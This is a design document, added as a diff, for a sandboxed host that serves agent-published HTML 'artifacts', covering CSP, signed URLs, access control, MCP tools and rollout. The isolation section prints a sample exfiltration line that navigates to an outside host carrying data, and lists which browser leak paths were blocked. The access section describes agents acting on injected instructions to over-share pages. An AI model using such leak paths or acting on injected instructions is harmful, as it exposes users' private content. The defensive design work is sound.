@@ -1,0 +1,493 @@
+# P — Artifact hosting
+
+Status: phases 1 and 2 of the [build order](#build-order) are built: storing,
+serving, and publishing from agents. Search is not. The operator's
+choices are recorded under [Decisions](#decisions).
+
+## Scope
+
+ctxlayer stores, serves and indexes single-file HTML pages ("artifacts")
+produced by an agent, so that they can be found and opened by anyone signed in
+to the deployment, without a claude.ai account.
+
+| In v1 | Not in v1 |
+|---|---|
+| One self-contained HTML file per artifact, up to 10 MiB | Multi-file sites, separate assets |
+| Private or org-wide visibility | Anonymous public links |
+| Immutable versions, revert | Comments, collaborative editing |
+| Publish and read over MCP | Inline rendering in the Claude conversation |
+| Search through `search_docs` / `/api/search` | Live data, shared storage, `window.claude.*` |
+
+An artifact that calls `window.claude.*` still loads. Those calls fail, because
+the runtime is supplied by claude.ai.
+
+## Architecture
+
+```
+agent ── publish_artifact ──► /mcp (both lanes) ──► D1 + R2
+  └───── PUT file ──────────► artifact host /_artifact/upload/<token> ──► D1 + R2
+
+browser ─► app host  /a/:id   (SPA, session cookie)
+             │ GET /api/artifacts/:id/view-url
+             └ <iframe> ─► artifact host /_artifact/view/<token>  (no cookie)
+```
+
+The same Worker serves both hosts. The artifact host answers only
+`/_artifact/*`.
+
+## Permanent address
+
+`https://<app host>/a/<id>` is a public contract. People put it in documents and
+messages, so its shape does not change (`artifactPath` in `packages/shared`).
+
+| Event | Address |
+|---|---|
+| New version, revert, new title, share, unshare | Same. It shows the current version |
+| Artifact deleted, or private to someone else | "Does not exist". The id is never given to another page |
+| Reader signed out | Sign-in, then back to the page |
+| Artifact host renamed | Same. That host appears only in the short-lived URLs inside the page |
+| App host renamed | Changes, unless the old host redirects |
+
+- The id is random. The slug is accepted by the MCP tools but is not in the address,
+  because it is derived from the title.
+- `/a/<name>.md` belongs to a document in a root folder named `a`. Artifact ids
+  contain no dot.
+- Upload and view URLs are credentials with a short life, and are not addresses.
+
+## Serving and isolation
+
+An artifact runs arbitrary JavaScript. Served from the app origin, it could call
+`/api/*` as the viewer. Four controls apply.
+
+### 1. Separate host
+
+New optional var `ARTIFACT_PUBLIC_URL`, e.g. `https://artifacts.<deployment>`.
+Unset means the feature is off: routes return 404, and the MCP tools and SPA
+menu entry are not registered. There is no same-host fallback.
+
+- `util/artifact-host.ts` follows the pattern of `util/mcp-host.ts`, and runs in
+  `index.ts` before the OAuthProvider. On the artifact host, any Worker path
+  other than `/_artifact/*` returns 404. On other hosts, `/_artifact/*` returns
+  404. This also prevents a session cookie being issued on the artifact host.
+- `/_artifact/*` is added to `run_worker_first` in `wrangler.toml` and in the
+  per-deployment templates. That list has no documented hostname syntax, so other paths
+  on the artifact host can return the SPA shell. The shell cannot sign in there,
+  because `/api`, `/idp` and `/oauth` return 404.
+- A sibling subdomain is sufficient. The session cookie is `__Host-` prefixed
+  and is not sent to it.
+
+### 2. Signed view URL
+
+The artifact host has no session, so the URL is the credential.
+
+- Payload: `{ artifactId, revisionId, exp }`, valid for 60 seconds.
+- Signature: `hmacSign` from `auth/session.ts` with `SESSION_COOKIE_SECRET`, over
+  `artifact-view:v1.<body>`. The prefix prevents a view token being accepted as a
+  session cookie, or the reverse. Upload tokens use `artifact-upload:v1.`.
+- `/api/artifacts/:id/view-url` runs `requireUser` and the read check before
+  signing. The view route re-reads the artifact row, so deletion takes effect
+  immediately. Unsharing takes effect within 60 seconds.
+- Request URLs appear in Workers Logs (`invocation_logs = true`). The short
+  lifetime limits the use of a logged token.
+
+### 3. Response policy
+
+```
+Content-Security-Policy:
+  sandbox allow-scripts allow-modals allow-downloads allow-popups allow-popups-to-escape-sandbox;
+  default-src 'none';
+  script-src 'unsafe-inline' 'unsafe-eval' blob: <script CDNs>;
+  style-src 'unsafe-inline' https://fonts.googleapis.com <script CDNs>;
+  font-src data: https://fonts.gstatic.com <script CDNs>;
+  img-src data: blob:; media-src data: blob:; worker-src blob:;
+  connect-src 'none'; form-action 'none'; base-uri 'none';
+  frame-ancestors <PUBLIC_BASE_URL>
+Content-Type: text/html; charset=utf-8
+X-Content-Type-Options: nosniff
+Referrer-Policy: no-referrer
+Cache-Control: private, no-store
+```
+
+- `allow-same-origin` is omitted. All artifacts share one host, and the opaque
+  origin is what stops one artifact reading another's storage. Consequence:
+  `localStorage` and `document.cookie` throw `SecurityError`.
+- Script CDNs: `cdnjs.cloudflare.com`, `cdn.jsdelivr.net`, `unpkg.com`,
+  `cdn.tailwindcss.com`, `code.jquery.com`. These are the hosts Claude's own
+  artifact guidance uses, so existing pages keep working.
+- The iframe carries the same `sandbox` tokens. The SPA exchanges no
+  `postMessage` with it.
+
+### 4. `frame-src` on the app
+
+The SPA policy in `apps/web/public/_headers` has `frame-src 'none'`. It becomes
+`frame-src <ARTIFACT_PUBLIC_URL>`, injected into `dist/_headers` by
+`scripts/deploy.mjs`, next to the existing HSTS injection. One build serves
+several deployments, so the injection must **replace** the value on each run. The
+HSTS step only appends when absent, and that logic is not reusable here.
+
+This directive also closes a data path that the artifact's own policy leaves
+open: `location.href = 'https://other/?data'`.
+
+Tested 2026-12-22, headless Chrome 159, artifact page with the sandbox and
+`connect-src 'none'`:
+
+| Parent `frame-src` | `fetch` | Image request | Self-navigation |
+|---|---|---|---|
+| `*` | blocked | blocked | **reached the other host** |
+| artifact host only | blocked | blocked | blocked |
+
+The built viewer gave the same result in Chrome on 2026-12-22, and
+`localStorage`, `document.cookie` and parent access were blocked too.
+Firefox and Safari are untested. The CSP3 text we read does not settle the
+behaviour, so all three browsers belong in the acceptance tests.
+
+### Residual exposure
+
+- A popup opened on a click can carry data in its URL. Removing `allow-popups`
+  closes this and also disables outbound links.
+- WebRTC is not reliably covered by CSP.
+- The data at risk is the page's own content and what a viewer types into it.
+  The viewer's session is not reachable.
+- A page can imitate a sign-in form. The pill sits outside the
+  iframe on every page. The author is one click away in its menu, not always visible.
+
+### Cloudflare Access
+
+On a deployment behind Access, the artifact host must be reachable without an
+Access login. An Access redirect inside the iframe is blocked by `frame-src`, and
+`curl` uploads carry no Access session. The signed token is the gate, as the
+bearer token is on the dedicated MCP host.
+
+## Storage
+
+Migration `0044_artifacts.sql`:
+
+```sql
+CREATE TABLE artifacts (
+  id             TEXT PRIMARY KEY,
+  slug           TEXT NOT NULL UNIQUE,
+  title          TEXT NOT NULL,
+  description    TEXT NOT NULL,
+  visibility     TEXT NOT NULL DEFAULT 'private'
+                 CHECK (visibility IN ('private', 'org')),
+  current_rev_id TEXT,              -- NULL until the first upload lands
+  chunk_count    INTEGER NOT NULL DEFAULT 0,
+  created_by     TEXT REFERENCES users(id) ON DELETE SET NULL,
+  created_at     INTEGER NOT NULL,
+  updated_at     INTEGER NOT NULL,
+  deleted_at     INTEGER
+);
+CREATE INDEX idx_artifacts_updated ON artifacts(updated_at DESC)
+  WHERE deleted_at IS NULL;
+
+CREATE TABLE artifact_revisions (
+  id           TEXT PRIMARY KEY,
+  artifact_id  TEXT NOT NULL REFERENCES artifacts(id) ON DELETE CASCADE,
+  author_id    TEXT REFERENCES users(id) ON DELETE SET NULL,
+  byte_size    INTEGER NOT NULL,
+  content_hash TEXT NOT NULL,
+  created_at   INTEGER NOT NULL,
+  stored_at    INTEGER              -- NULL while the R2 write is in flight
+);
+CREATE INDEX idx_artifact_revs ON artifact_revisions(artifact_id, created_at DESC);
+
+CREATE TABLE artifact_tags (
+  artifact_id TEXT NOT NULL REFERENCES artifacts(id) ON DELETE CASCADE,
+  tag_kind    TEXT NOT NULL CHECK (tag_kind IN ('team', 'product', 'tag')),
+  tag_value   TEXT NOT NULL,
+  PRIMARY KEY (artifact_id, tag_kind, tag_value)
+);
+CREATE INDEX idx_artifact_tags_lookup ON artifact_tags(tag_kind, tag_value);
+```
+
+- User references are nullable with `ON DELETE SET NULL`. `deleteUser` needs no
+  new statement, and the tables do not add to the parent-rebuild constraint in
+  `G-conventions.md` §G1. A deleted user's private artifacts remain
+  visible to admins only.
+- R2: `artifacts/{id}/revisions/{revId}.html` in `DOCS_BUCKET`, stored verbatim
+  and immutable. There is no snapshot object; `current_rev_id` is the pointer.
+  `revision-store.ts` is typed to BlockNote JSON, so this is a separate module,
+  `storage/artifacts-r2.ts`.
+- Claude writes artifact files without a doctype, because claude.ai adds the
+  document skeleton at publish. The view route adds doctype, charset and viewport
+  when the file has no doctype.
+- Nothing is purged. A deleted artifact stops opening at once; its rows and files
+  stay in storage. An artifact whose first upload never arrives stays as an
+  unlisted row.
+
+## Access
+
+`artifacts/artifact-access.ts`, matching `skill-access.ts`:
+
+- Read: admin, owner, or `visibility = 'org'`.
+- Write, share, revert, delete: owner or admin.
+- An artifact the caller cannot read returns the same result as one that does
+  not exist.
+- Team and product tags organize. They do not gate reads.
+- New artifacts are private. The owner shares one in the SPA, or asks an agent to,
+  through `share_artifact`.
+- An agent acting on injected instructions can therefore share the caller's own
+  artifacts with the organization. Limits on this:
+  - Sharing is a separate tool, never a side effect of `publish_artifact`. Clients
+    that ask for approval per tool can ask for this one alone.
+  - It is owner-only. An admin changes another person's artifact in the SPA, so an
+    admin's agent cannot expose someone else's private page.
+  - The tool description limits it to an explicit request from the user. This is
+    guidance, not enforcement.
+  - Reach is the organization. There is no public link.
+  - Each change is audited, marked `via: agent` when a tool made it, and the owner
+    can reverse it.
+- The tools give an admin's agent the rights of a plain member. It cannot read or
+  change another person's private artifact.
+- A new version of a shared artifact is live immediately. The agent is told so in
+  the tool result.
+
+## Interfaces
+
+### MCP tools
+
+The tools are absent when `ARTIFACT_PUBLIC_URL` is unset.
+Defined once in `mcp/builtins/artifacts.ts` and added to `SHARED_BUILTINS`, which
+serves both lanes. They are appended at the end, so `RELOAD_UPSTREAMS_POSITION` is
+unaffected. Titles and descriptions go in `packages/shared/src/builtin-tools.ts`.
+
+| Tool | Input | Result |
+|---|---|---|
+| `publish_artifact` | `title`, `description`, `tags?`, `artifact?` (address, id or slug, to add a version), `html?` | With `html`: stored, returns the permanent address. Without: also returns an upload URL and command |
+| `share_artifact` | `artifact`, `visibility`: `org` or `private` | New visibility and address. Owner only |
+| `list_artifacts` | `query?`, `mine?`, `limit?` | Title, description, author, visibility, address. Matches title, description, author and tags, including the caller's private artifacts |
+| `get_artifact` | `artifact`, `format`: `text` (default), `html` or `download_url` | Extracted text, the source, or a 60-second URL to fetch the source with a shell |
+
+- With `artifact`, a given title, description or tag list replaces the current one at
+  once, also when the file is still to be uploaded. Omitted ones are kept.
+  They belong to the artifact, not to a version, so a revert leaves them as they are.
+- `html` is limited to 256 KiB. It costs the model a full rewrite of the page, so
+  the tool description directs clients with a shell to the upload URL.
+- `get_artifact` returns at most 256 KiB inline. Longer text is cut off; longer source
+  is refused with a pointer to `download_url`.
+- `get_artifact` output passes through `sanitizeUntrustedText`. Pages can contain
+  upstream text, and the `⟦ctxlayer⟧` marker must stay unforgeable.
+- The static server instructions do not mention the tools. Their descriptions and the
+  skill do.
+
+### Upload
+
+`PUT <artifact host>/_artifact/upload/<token>`, raw HTML body, limit 10 MiB.
+
+1. The token carries `{ userId, artifactId, revisionId, exp }`, valid 10 minutes.
+2. The handler verifies it, re-checks that the user is active and owns the artifact, and
+   reads the body with the size cap.
+3. It inserts the revision row. The primary key makes the token single-use: a
+   second request conflicts and returns 409 before any R2 write.
+4. It writes R2, then sets `stored_at` and `current_rev_id` in one batch.
+
+If step 4 fails, the row is removed so that the token can be retried. If the
+Worker stops between steps, the row keeps `stored_at = NULL`, is not listed, and a
+new URL is required.
+
+### REST
+
+`/api/artifacts`, `requireUser`, `requireCsrf` on every mutation, audited through
+`auditFromCtx`: list, read, change visibility, delete, list versions,
+revert, `view-url`. Only the owner and admins can list or open earlier versions;
+other readers get the current one.
+
+No REST route adds a page or a version, or changes title, description or tags.
+Those come from `publish_artifact` only.
+
+### SPA
+
+- `/app/artifacts`: list with search, tag filter, and "Mine". It has no upload.
+- `/a/:id`: the iframe fills the window, outside the app shell. A corner
+  pill, "Hosted on ctxlayer", opens a menu with title, author, sharing, versions
+  (view and restore) and delete.
+
+The share link is the [permanent address](#permanent-address).
+
+## Search
+
+Org-visible artifacts are indexed in the existing dense and lexical indexes.
+Private artifacts are never embedded; `list_artifacts` covers them for the owner.
+
+| Area | Change |
+|---|---|
+| `queues/reindex-consumer.ts` | Accept a second message shape, `{ artifactId, revisionId }`. Text comes from `HTMLRewriter`, excluding `script` and `style` |
+| `rag/index.ts` | Optional `kind: 'artifact'` in chunk metadata. `docId` holds the artifact id |
+| `rag/search.ts` | Resolve artifact ids against D1 and drop any not live and org-visible, before reranking |
+| `McpSearchHit`, `SearchDocGroup` | Optional `kind`, so the agent calls `get_artifact` and the SPA links to the viewer |
+| Share | Enqueue indexing of the current version |
+| Unshare, delete | Delete vectors. The D1 check covers the interval |
+| `api/admin-docs.ts` | "Reindex all" includes artifacts |
+
+The D1 check is required. `search_docs` returns raw hits without confirming the
+document exists, so an unshared artifact would otherwise remain readable in
+snippets. A page rendered entirely by JavaScript yields no text, so title and
+description are always embedded.
+
+## Enabling it in Claude clients
+
+Checked against the Claude documentation on 2026-12-22. No documented setting
+points Claude's built-in Artifact tool at another host. The extension points are
+the connector, a skill, a plugin and, where hooks run, a hook.
+
+### What each client supports
+
+| | Claude Code (CLI, desktop Code tab) | Cowork | Chat (desktop, web) |
+|---|---|---|---|
+| ctxlayer tools through the connector | Yes | Yes | Yes |
+| Skill that says when to publish here | Yes | Yes | Yes |
+| Hook on the built-in Artifact tool | Yes | Hooks run in sessions on the user's computer; matching `Artifact` is untested | No, except in the unified chat and Cowork experience |
+| Upload by `curl` | Yes | Only if an admin allows the artifact host under **Organization settings > Capabilities > Additional allowed domains** | Not documented; assume no |
+| Fallback | – | Inline `html`, 256 KiB | Inline `html`, 256 KiB |
+
+### Level 1: connector and skill
+
+Deploying the four tools makes them available to every connected user. A skill,
+[`skills/publish-artifact`](../../skills/publish-artifact/SKILL.md), then supplies the
+behaviour. The operator imports it as an org skill:
+
+- When the user asks to publish or share a page inside the organization, use
+  `publish_artifact`, not the built-in tool.
+- With a shell: write the file, request an upload URL, `curl -T` the file.
+  Without one: pass `html`.
+- To update, pass the existing artifact's id. To edit a page, fetch it with
+  `format: "download_url"`, or `"html"` without a shell.
+- Call `share_artifact` only when the user asked to share or named an audience in the
+  organization. Otherwise the artifact stays private.
+- Return the permanent address, and say who can open it.
+
+ctxlayer already serves org skills to clients that support the MCP skills
+extension, so an org skill needs no installation there. Other clients receive it
+through the plugin. The skill is guidance: Claude can still choose the built-in
+tool.
+
+### Level 2: plugin
+
+One plugin in the organization's private marketplace repository serves all
+clients. Each client skips the components it does not load.
+
+```
+plugins/artifacts/
+  .claude-plugin/plugin.json
+  .mcp.json                          → the deployment's /mcp URL
+  skills/publish-artifact/SKILL.md
+```
+
+| Audience | Distribution |
+|---|---|
+| Chat, Cowork, and Claude Code sessions that sync from a claude.ai account | **Organization settings > Plugins & skills**, synced from the repository, set to **Installed by default** or **Required** |
+| Other Claude Code installations | Managed settings: `extraKnownMarketplaces` and `enabledPlugins` |
+
+Claude Code synchronizes account plugins from v2.1.273. If both routes deliver the
+plugin, the managed copy is used. The repository must be private or internal, and
+the plugin must not have a top-level `bin/` directory.
+
+### Level 3: redirect the built-in tool (Claude Code)
+
+A `PreToolUse` hook with matcher `Artifact` denies the call and returns a reason
+that Claude reads:
+
+```json
+{ "hookSpecificOutput": {
+    "hookEventName": "PreToolUse",
+    "permissionDecision": "deny",
+    "permissionDecisionReason": "Publish this page with ctxlayer publish_artifact, using the upload URL." } }
+```
+
+The hook must deny only new plain pages: `action` absent or `publish`, with no
+`url` and no `type_url`. Denying every call would also block reading claude.ai
+artifacts and creating slide decks or documents.
+
+An `mcp_tool` hook cannot do the publishing itself. It can pass
+`${tool_input.file_path}`, but a remote server cannot read that local path.
+
+Turning the built-in tool off is the stricter alternative:
+
+| Scope | Setting |
+|---|---|
+| One user or project | `"enableArtifact": false`, or `Artifact` in `permissions.deny` |
+| Managed machines | `"enableArtifact": false` in managed settings |
+| Whole organization, all clients | **Organization settings > Artifacts** toggle. Existing artifacts can then no longer be opened |
+
+### Mechanisms not used in v1
+
+| Mechanism | Reason |
+|---|---|
+| MCP file transfer (`io.modelcontextprotocol/files`, beta) | Passes files from chat to a connector without inline HTML. Requires a listing in the Connectors Directory and file hosts approved by Anthropic. A connector added by URL does not qualify |
+| MCP Apps with an embedded site | Would show the artifact inside the conversation. For connectors added by URL, embedding is limited to certain organizations and needs user approval. It also requires Claude's hosts in `frame-ancestors` |
+| Local MCP server (`.mcpb`) | Could read and upload local files, but does not run in chat and adds an installation. `curl` covers the same cases |
+
+### Rollout
+
+Level 1 ships with the tools. The plugin follows if clients without the MCP skills
+extension need it. The built-in Artifact tool stays on. Level 3 is
+documented but not planned: a denied built-in call leaves the user without a page if
+the upload fails.
+
+## Configuration
+
+| Item | Change |
+|---|---|
+| `ARTIFACT_PUBLIC_URL` | New `[vars]` entry and `env.ts` field |
+| Route | Additional `custom_domain` route, rendered like the MCP host |
+| `run_worker_first` | Add `/_artifact/*` |
+| `scripts/deploy.mjs` | Replace `frame-src` per deployment |
+| Local dev | `https://127.0.0.1:8787`. The mkcert certificate already covers it, and it is a different host from `localhost` |
+
+No new Cloudflare resource is needed. D1, R2, Vectorize and the reindex queue are
+existing bindings.
+
+## Build order
+
+1. **Store and serve** (built). Migration, R2 module, artifact host, view tokens, REST,
+   SPA pages, deploy changes.
+2. **Publish from agents** (built). Permanent address, four tools, upload route, skill.
+3. **Search.** Indexing, retrieval filter, result types.
+
+## Acceptance tests
+
+- Artifact host: `/api/me`, `/idp/*`, `/oauth/*` and `/mcp` return 404. App host:
+  `/_artifact/*` returns 404.
+- A view token is rejected as a session cookie, a session cookie as a view token,
+  and an upload token as a view token.
+- Expired token, deleted artifact, suspended uploader and reused upload token are
+  each rejected.
+- A private artifact is absent from `list_artifacts`, `get_artifact`,
+  `search_docs` and `/api/search` for another user, including directly after
+  unsharing.
+- Both MCP lanes return identical results for the four tools.
+- In Chrome, Firefox and Safari: a page attempting `fetch`, an image request,
+  self-navigation, `localStorage` and parent access is blocked on each.
+- `publish_artifact` never changes visibility. `share_artifact` is refused for
+  anyone but the owner, admins included, and writes an audit row.
+- From Claude Code, Cowork and chat: "publish this page for my team" results in a
+  ctxlayer artifact. Record which upload path each client used.
+- Two consecutive deploys with different hosts from one build each carry their own
+  `frame-src`.
+
+## Alternatives considered
+
+| Option | Reason not chosen |
+|---|---|
+| Same host with a `sandbox` header only | One missing header would expose the session |
+| One subdomain per artifact | Wildcard certificate and DNS per deployment. The opaque origin already separates artifacts |
+| Cookie session on the artifact host | A second sign-in, and a credential next to untrusted script |
+| `documents` with a new `kind` | Documents are Yjs-owned BlockNote content with git write-back and open read. HTML shares none of these |
+| Separate Vectorize index | A new resource per deployment, and results from two indexes to merge |
+| HTML as a tool argument only | The model regenerates the page on every publish |
+
+## Decisions
+
+Taken by the operator on 2026-12-22.
+
+| Question | Decision |
+|---|---|
+| Host name | `artifacts.<domain>` on each deployment. It is not part of share links, so it can change later |
+| Audience | Private or whole organization. Team, product and role grants, as on upstreams, were considered and left out |
+| Who may share with the organization | The owner in the SPA, or an agent when the user asks |
+| How pages get in | Through the publish skill only. The SPA has no upload |
+| Editable details | None in the SPA. Title, description and tags are what the last publish sent |
+| Address | Permanent, see [above](#permanent-address) |
+| Cleanup of deleted pages | None |
+| External scripts | Allowed from the listed CDNs. Viewers' browsers contact those hosts |
+| Built-in Artifact tool in Claude Code | Stays on. The skill guides the choice |
